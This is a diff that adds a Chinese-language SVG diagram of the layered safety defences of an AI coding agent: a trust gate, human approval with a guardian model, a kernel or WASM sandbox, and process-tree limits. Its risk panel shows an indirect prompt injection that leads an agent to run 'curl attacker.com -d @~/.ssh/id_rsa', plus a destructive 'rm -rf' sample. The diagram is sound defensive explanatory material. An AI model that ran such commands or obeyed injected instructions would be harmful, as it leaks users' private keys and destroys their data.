@@ -1,0 +1,125 @@
+<svg xmlns="http://www.w3.org/2000/svg" width="1200" height="574" viewBox="0 0 1200 574">
+
+  <defs>
+    <filter id="shadow" x="-4%" y="-6%" width="108%" height="116%">
+      <feDropShadow dx="0" dy="3" stdDeviation="4" flood-color="#0f172a" flood-opacity="0.08"/>
+    </filter>
+    <marker id="arrow" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#475569"/>
+    </marker>
+    <marker id="arrow-blue" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#2563eb"/>
+    </marker>
+    <marker id="arrow-red" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#dc2626"/>
+    </marker>
+    <marker id="arrow-green" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto-start-reverse">
+      <path d="M 0 1 L 10 5 L 0 9 z" fill="#059669"/>
+    </marker>
+  </defs>
+  <style>
+    .title { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 24px; font-weight: 700; fill: #0f172a; }
+    .subtitle { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 13px; fill: #64748b; }
+    .h2 { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 16px; font-weight: 700; fill: #0f172a; }
+    .h2-light { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 16px; font-weight: 700; fill: #ffffff; }
+    .h3 { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 13.5px; font-weight: 700; fill: #1e293b; }
+    .h3-light { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 13.5px; font-weight: 700; fill: #ffffff; }
+    .body { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 12.5px; fill: #334155; }
+    .small { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 11px; fill: #475569; }
+    .small-light { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 11.5px; fill: #e2e8f0; }
+    .small-muted { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 11.5px; fill: #94a3b8; }
+    .small-gold { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 11.5px; font-weight: 700; fill: #fde047; }
+    .small-mint { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 11.5px; fill: #6ee7b7; }
+    .small-rose { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 11.5px; fill: #fca5a5; }
+    .mono { font-family: Menlo, SF Mono, Monaco, monospace; font-size: 11px; fill: #1e293b; }
+    .mono-sky { font-family: Menlo, SF Mono, Monaco, monospace; font-size: 11px; fill: #38bdf8; }
+    .mono-mint { font-family: Menlo, SF Mono, Monaco, monospace; font-size: 11px; fill: #6ee7b7; }
+    .mono-gold { font-family: Menlo, SF Mono, Monaco, monospace; font-size: 11px; fill: #fde047; }
+    .badge { font-family: PingFang SC, Hiragino Sans GB, Heiti SC, Noto Sans CJK SC, sans-serif; font-size: 11.5px; font-weight: 700; fill: #ffffff; }
+  </style>
+
+  <rect width="1200" height="574" fill="#f8fafc" rx="12"/>
+
+  <text x="40" y="46" class="title">第五层解剖：执行引擎与四重纵深安全防线</text>
+  <text x="40" y="70" class="subtitle">大模型是概率模型且易受提示词注入影响——必须用确定性代码与内核沙盒守住操作系统底线</text>
+
+  <g filter="url(#shadow)">
+    <rect x="40" y="114" width="210" height="420" rx="12" fill="#fff1f2" stroke="#f43f5e" stroke-width="1.5"/>
+    <rect x="40" y="114" width="210" height="40" rx="12" fill="#e11d48"/>
+    <text x="145" y="140" text-anchor="middle" class="badge">来自 LLM 的工具调用</text>
+    <text x="58" y="182" class="h3" style="fill:#9f1239">潜在风险来源：</text>
+    <text x="58" y="210" class="small">1. 大模型幻觉编造危险命令</text>
+    <text x="58" y="232" class="mono" style="fill:#be123c">rm -rf /tmp/ *</text>
+    <text x="58" y="264" class="small">2. 间接提示词注入</text>
+    <text x="58" y="284" class="small">网页/PDF/陌生仓库藏恶意指令</text>
+    <text x="58" y="306" class="mono" style="fill:#be123c">curl attacker.com</text>
+    <text x="58" y="324" class="mono" style="fill:#be123c">-d @~/.ssh/id_rsa</text>
+    <text x="58" y="358" class="small">3. 资源耗尽与僵尸进程</text>
+    <text x="58" y="378" class="small">死循环 / 百万行日志炸爆上下文</text>
+    <text x="58" y="410" class="small">4. 并发写文件覆盖</text>
+    <text x="58" y="430" class="small">两路 edit 同时修改同一文件</text>
+    <rect x="56" y="462" width="178" height="52" rx="6" fill="#ffffff" stroke="#fda4af"/>
+    <text x="145" y="484" text-anchor="middle" class="small" style="fill:#be123c; font-weight:700">核心铁律：</text>
+    <text x="145" y="502" text-anchor="middle" class="small" style="fill:#881337">绝不靠 Prompt 守安全！</text>
+  </g>
+
+  <g filter="url(#shadow)">
+    <rect x="296" y="114" width="610" height="92" rx="10" fill="#ffffff" stroke="#f59e0b" stroke-width="1.5"/>
+    <rect x="296" y="114" width="12" height="92" rx="4" fill="#f59e0b"/>
+    <text x="324" y="142" class="h3" style="fill:#b45309">防线 1：项目信任闸门（Project Trust Gate）</text>
+    <text x="324" y="164" class="small">实测 Pi project-trust.js：进入陌生目录前强制询问是否信任，拒绝自动加载恶意 .pi/ 扩展与钩子</text>
+    <text x="324" y="186" class="mono" style="fill:#78350f">默认策略：ask ｜ 无 UI 后台模式默认 Fail-Closed (返回 false)</text>
+  </g>
+
+  <g filter="url(#shadow)">
+    <rect x="296" y="222" width="610" height="96" rx="10" fill="#ffffff" stroke="#2563eb" stroke-width="1.5"/>
+    <rect x="296" y="222" width="12" height="96" rx="4" fill="#2563eb"/>
+    <text x="324" y="250" class="h3" style="fill:#1d4ed8">防线 2：人在回路审批与守门模型（HITL + Guardian）</text>
+    <text x="324" y="272" class="small">L0 只读自动放行 ｜ L1 沙盒内写受控放行 ｜ L2 删文件/联网/git push 强制暂停弹窗审批</text>
+    <text x="324" y="294" class="mono" style="fill:#1e40af">命令含 $(...) / $VAR / eval 时禁用前缀白名单 ｜ Codex 实测表：guardian_review_feedback</text>
+  </g>
+
+  <g filter="url(#shadow)">
+    <rect x="296" y="334" width="610" height="96" rx="10" fill="#ffffff" stroke="#7c3aed" stroke-width="1.5"/>
+    <rect x="296" y="334" width="12" height="96" rx="4" fill="#7c3aed"/>
+    <text x="324" y="362" class="h3" style="fill:#6d28d9">防线 3：OS 内核沙盒 &amp; WASM 微沙盒（Isolation）</text>
+    <text x="324" y="384" class="small">macOS Seatbelt / Linux 容器：锁定工作区读写白名单 + 默认断网，越权直接内核报 Operation not permitted</text>
+    <text x="324" y="406" class="mono" style="fill:#5b21b6">Pi 实测模块：@earendil-works/pi-codemode (QuickJS WASI 无宿主权限微沙盒)</text>
+  </g>
+
+  <g filter="url(#shadow)">
+    <rect x="296" y="446" width="610" height="88" rx="10" fill="#ffffff" stroke="#059669" stroke-width="1.5"/>
+    <rect x="296" y="446" width="12" height="88" rx="4" fill="#059669"/>
+    <text x="324" y="474" class="h3" style="fill:#047857">防线 4：进程树强杀、文件锁与输出截断（Runtime Guard）</text>
+    <text x="324" y="496" class="small">Pi bash.js：独立进程组 detached:true + 超时按 -pid 杀整棵进程树 + file-mutation-queue.js 写串行化</text>
+    <text x="324" y="518" class="mono" style="fill:#065f46">truncate.js 硬顶：DEFAULT_MAX_LINES = 2000 ｜ DEFAULT_MAX_BYTES = 50KB</text>
+  </g>
+
+  <g filter="url(#shadow)">
+    <rect x="952" y="114" width="208" height="420" rx="12" fill="#0f172a"/>
+    <text x="1056" y="156" text-anchor="middle" class="h2-light">宿主机操作系统</text>
+    <text x="1056" y="180" text-anchor="middle" class="small-mint">受保护的真实世界</text>
+    <line x1="974" y1="198" x2="1138" y2="198" stroke="#334155"/>
+    <text x="974" y="232" class="small-light">✔ 工作区代码与文档</text>
+    <text x="974" y="258" class="small-light">✔ 本地开发工具与编译器</text>
+    <text x="974" y="296" class="small-rose">✖ ~/.ssh 私钥（隔离）</text>
+    <text x="974" y="322" class="small-rose">✖ ~/.config/gh（隔离）</text>
+    <text x="974" y="348" class="small-rose">✖ 未授权目录（隔离）</text>
+    <text x="974" y="374" class="small-rose">✖ 未批准外网（断网）</text>
+    <rect x="972" y="418" width="168" height="92" rx="8" fill="#1e293b" stroke="#10b981"/>
+    <text x="1056" y="446" text-anchor="middle" class="badge" style="fill:#34d399">最坏情况兜底</text>
+    <text x="1056" y="470" text-anchor="middle" class="small-light">即便大模型彻底失智</text>
+    <text x="1056" y="490" text-anchor="middle" class="small-light">也掀不翻宿主机桌子</text>
+  </g>
+
+  <line x1="250" y1="324" x2="294" y2="160" stroke="#e11d48" stroke-width="1.8" marker-end="url(#arrow-red)"/>
+  <line x1="250" y1="324" x2="294" y2="270" stroke="#e11d48" stroke-width="1.8" marker-end="url(#arrow-red)"/>
+  <line x1="250" y1="324" x2="294" y2="382" stroke="#e11d48" stroke-width="1.8" marker-end="url(#arrow-red)"/>
+  <line x1="250" y1="324" x2="294" y2="490" stroke="#e11d48" stroke-width="1.8" marker-end="url(#arrow-red)"/>
+
+  <line x1="906" y1="160" x2="950" y2="324" stroke="#059669" stroke-width="1.8" marker-end="url(#arrow-green)"/>
+  <line x1="906" y1="270" x2="950" y2="324" stroke="#059669" stroke-width="1.8" marker-end="url(#arrow-green)"/>
+  <line x1="906" y1="382" x2="950" y2="324" stroke="#059669" stroke-width="1.8" marker-end="url(#arrow-green)"/>
+  <line x1="906" y1="490" x2="950" y2="324" stroke="#059669" stroke-width="1.8" marker-end="url(#arrow-green)"/>
+
+</svg>
